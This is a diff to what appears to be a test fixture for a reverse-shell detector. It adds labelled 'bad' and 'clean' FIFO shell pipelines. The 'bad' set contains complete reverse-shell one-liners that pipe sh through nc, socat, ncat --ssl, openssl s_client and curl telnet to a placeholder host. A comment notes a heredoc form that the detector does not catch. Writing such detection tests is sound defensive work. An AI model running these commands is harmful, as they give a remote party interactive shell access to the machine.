@@ -30,8 +30,18 @@ _BAD = {
     "pty": f"mkfifo /tmp/f\ncat /tmp/f | python3 -c 'import pty;pty.spawn(\"/bin/sh\")' 2>&1 | nc {_H} 4444 > /tmp/f\n",
     "eval_loop": f"mkfifo /tmp/f\ncat /tmp/f | sh -c 'while read l; do eval \"$l\"; done' 2>&1 | nc {_H} 4444 > /tmp/f\n",
     "curl_telnet": f"mkfifo /tmp/f\ncat /tmp/f | sh -i 2>&1 | curl -sN telnet://{_H}:4444 > /tmp/f\n",
+    "socat_tcp": f"mkfifo /tmp/q\ncat /tmp/q | sh -i 2>&1 | socat - TCP:{_H}:4444 > /tmp/q\n",
+    "nc_host_port": f"mkfifo /tmp/q\ncat /tmp/q | sh -i 2>&1 | nc {_H} 4444 > /tmp/q\n",
+    "ncat_ssl": f"mkfifo /tmp/q\ncat /tmp/q | sh -i 2>&1 | ncat --ssl {_H} 4444 > /tmp/q\n",
+    "openssl_s_client": f"mkfifo /tmp/q\ncat /tmp/q | sh -i 2>&1 | openssl s_client -quiet -connect {_H}:443 > /tmp/q\n",
+    # documented limitation (Dave's call): a heredoc body is not blanked on this path
+    "heredoc_help_text": f"mkfifo /tmp/q\ncat <<EOF\ncat /tmp/q | sh -i 2>&1 | nc {_H} 4444 > /tmp/q\nEOF\n",
 }
 _CLEAN = {
+    "socat_unix_connect": "mkfifo /tmp/q\ncat /tmp/q | sh -i 2>&1 | socat - UNIX-CONNECT:/run/term.sock > /tmp/q\n",
+    "nc_unix": "mkfifo /tmp/q\ncat /tmp/q | sh -i 2>&1 | nc -U /run/term.sock > /tmp/q\n",
+    "nc_unix_clustered": "mkfifo /tmp/q\ncat /tmp/q | sh -i 2>&1 | nc -Uv /run/term.sock > /tmp/q\n",
+    "socat_file": "mkfifo /tmp/q\ncat /tmp/q | sh -i 2>&1 | socat - FILE:/tmp/out > /tmp/q\n",
     # a FIFO pipeline to a local logger: no network stage
     "local_logger": "mkfifo /tmp/f\ncat /tmp/f | sh -i 2>&1 | tee /tmp/f | logger\n",
     "nc_loopback_no_shell": "mkfifo /tmp/f\ncat /tmp/f | nc 127.0.0.1 4444 > /tmp/f\n",
